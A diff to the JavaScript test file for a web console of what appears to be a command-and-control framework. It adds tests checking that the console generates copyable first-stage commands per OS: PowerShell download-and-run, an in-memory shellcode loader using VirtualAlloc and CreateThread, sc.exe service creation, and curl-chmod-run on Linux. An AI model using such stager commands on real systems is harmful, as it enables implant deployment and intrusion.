@@ -186,14 +186,41 @@ test('classic script order, main delegation, responsive styles, Generate guidanc
   for (const phrase of ['构建与 HTTP Staging', '全量替换', '应用空集合', '第一阶段载荷', '不是 C2 端点', '没有活动的 HTTP(S) 监听器', 'MSF stager', '配置 HTTP Staging']) assert.ok(i18n.includes(phrase), phrase);
 });
 
-test('build and staging normalization is deterministic and curl examples are shell-quoted', () => {
+test('download names and OS/format-specific first-stage commands are actionable and shell-quoted', () => {
   const builds = BuildsUI.normalizeBuilds([build('zeta'), build('alpha'), build('alpha')]);
   assert.deepEqual(builds.map(item => item.name), ['alpha', 'zeta']);
   const cards = BuildsUI.normalizeStaging([{ name: 'alpha', resourceId: 42, urls: ['https://b/stage?id=42', 'https://a/stage?id=42', 'https://a/stage?id=42'] }]);
   assert.deepEqual(cards[0].urls, ['https://a/stage?id=42', 'https://b/stage?id=42']);
   assert.equal(BuildsUI.downloadName({ name: 'win implant', goos: 'windows', format: 'executable' }), 'win_implant.exe');
+  assert.equal(BuildsUI.downloadName({ name: 'win', goos: 'windows', format: 'shared' }), 'win.dll');
+  assert.equal(BuildsUI.downloadName({ name: 'nix', goos: 'linux', format: 'shared' }), 'nix.so');
+  assert.equal(BuildsUI.downloadName({ name: 'mac', goos: 'darwin', format: 'shared' }), 'mac.dylib');
   assert.equal(BuildsUI.downloadName({ name: 'raw', goos: 'linux', format: 'shellcode' }), 'raw.bin');
-  assert.equal(BuildsUI.curlCommand("https://host/stage?id=42&x='", { name: 'raw', format: 'shellcode' }), `curl --fail --location --output 'raw.bin' 'https://host/stage?id=42&x='"'"''`);
+
+  const windowsExe = BuildsUI.firstStageCommand('https://host/stage?id=42', { name: 'alpha', goos: 'windows', goarch: 'amd64', format: 'executable' });
+  assert.equal(windowsExe.label, 'PowerShell: download and run');
+  assert.match(windowsExe.text, /Invoke-WebRequest/); assert.match(windowsExe.text, /Start-Process/);
+  assert.doesNotMatch(windowsExe.text, /curl /);
+
+  const windowsShellcode = BuildsUI.firstStageCommand('https://host/stage?id=77', { name: 'raw', goos: 'windows', goarch: 'amd64', format: 'shellcode' });
+  assert.match(windowsShellcode.label, /match process architecture/);
+  assert.match(windowsShellcode.text, /SecurityProtocolType\]::Tls12/);
+  assert.match(windowsShellcode.text, /DownloadData/);
+  assert.doesNotMatch(windowsShellcode.text, /\$env:TEMP|ReadAllBytes/);
+  for (const call of ['VirtualAlloc', 'CreateThread', 'WaitForSingleObject', 'Marshal']) assert.match(windowsShellcode.text, new RegExp(call));
+
+  const windowsService = BuildsUI.firstStageCommand('https://host/stage?id=88', { name: 'svc', goos: 'windows', format: 'service' });
+  assert.match(windowsService.text, /sc\.exe create/); assert.match(windowsService.text, /sc\.exe start/);
+
+  const linuxExe = BuildsUI.firstStageCommand("https://host/stage?id=42&x='", { name: 'nix', goos: 'linux', format: 'executable' });
+  assert.equal(linuxExe.label, 'sh: download, set executable, and run');
+  assert.match(linuxExe.text, /curl --fail --location --output 'nix' 'https:\/\/host\/stage\?id=42&x='"'"''/);
+  assert.match(linuxExe.text, /chmod \+x 'nix'/); assert.match(linuxExe.text, /'\.\/nix'/);
+  assert.doesNotMatch(linuxExe.text, /Invoke-WebRequest/);
+
+  const linuxShellcode = BuildsUI.firstStageCommand('https://host/raw', { name: 'raw', goos: 'linux', format: 'shellcode' });
+  assert.equal(linuxShellcode.label, 'sh: download only; provide a compatible loader');
+  assert.doesNotMatch(linuxShellcode.text, /chmod|Start-Process|VirtualAlloc/);
 });
 
 test('draft discard and apply submit exact replace-all sets including unselected builds', async t => {
@@ -245,7 +272,7 @@ test('empty draft is applied as an exact empty array and renders the empty activ
   assert.ok(h.toasts.some(item => item.message === 'Staging set cleared; no builds are staged'));
 });
 
-test('active cards expose ResourceID and URL copying, curl copy, shellcode guidance and listener prerequisite', async t => {
+test('active cards expose ResourceID and URL copying, OS command copy, shellcode loader and listener prerequisite', async t => {
   const first = 'https://one.example:8443/stage?id=42';
   const second = 'http://two.example:8080/stage?id=42';
   const app = {
@@ -268,7 +295,9 @@ test('active cards expose ResourceID and URL copying, curl copy, shellcode guida
   assert.equal((cards.match(/No active HTTP\(S\) listener\./g) || []).length, 1);
   assert.match(cards, /No active HTTP\(S\) listener\./);
   assert.match(cards, /Start an HTTP or HTTPS listener in Listeners/);
-  assert.match(cards, /MSF stager/); assert.match(cards, /custom stager/);
+  assert.match(cards, /PowerShell: download and run/);
+  assert.match(cards, /Invoke-WebRequest/);
+  assert.match(cards, /VirtualAlloc/);
   for (const url of [first, second]) {
     h.click(h.action('copy-url', url)); await settle();
     assert.ok(h.copied.includes(url));
@@ -276,8 +305,11 @@ test('active cards expose ResourceID and URL copying, curl copy, shellcode guida
   h.click(h.action('copy-resource-id', '42')); await settle();
   assert.equal(h.copied.at(-1), '42');
   assert.equal(h.toasts.at(-1).message, 'ResourceID copied');
-  h.click(h.action('copy-curl', BuildsUI.curlCommand(second, build('alpha')))); await settle();
-  assert.equal(h.copied.at(-1), `curl --fail --location --output 'alpha.exe' '${second}'`);
+  h.click(h.action('copy-command', BuildsUI.firstStageCommand(second, build('alpha')).text)); await settle();
+  const command = h.copied.at(-1);
+  assert.match(command, /Invoke-WebRequest/);
+  assert.match(command, /Start-Process/);
+  assert.equal(h.toasts.at(-1).message, 'Command copied');
   h.click(h.action('open-listeners'));
   assert.equal(h.listenerOpens.length, 1);
 });
@@ -318,7 +350,7 @@ test('empty inventory and independent load failures expose explicit retry states
 
 for (const action of ['refresh', 'apply']) {
   for (const order of ['builds-first', 'staging-first']) {
-    test(`${action} coordinates ${order} responses into final table, guidance and curl filenames`, async t => {
+    test(`${action} coordinates ${order} responses into final table, guidance and command filenames`, async t => {
       const nextBuilds = deferred(), nextStaging = deferred();
       const finalBuilds = [build('alpha', true), build('raw', true, 'shellcode')];
       const finalStaging = [
@@ -361,7 +393,9 @@ for (const action of ['refresh', 'apply']) {
       assert.match(cards, /<strong>Executable:<\/strong>/);
       assert.match(cards, /<strong>Shellcode:<\/strong>/);
       assert.match(cards, /&#39;alpha\.exe&#39;/);
-      assert.match(cards, /&#39;raw\.bin&#39;/);
+      assert.match(cards, /System\.Net\.WebClient\)\.DownloadData/);
+      assert.match(cards, /VirtualAlloc/);
+      assert.doesNotMatch(cards, /&#39;raw\.bin&#39;/);
       assert.doesNotMatch(cards, /<strong>Other formats:<\/strong>/);
     });
   }
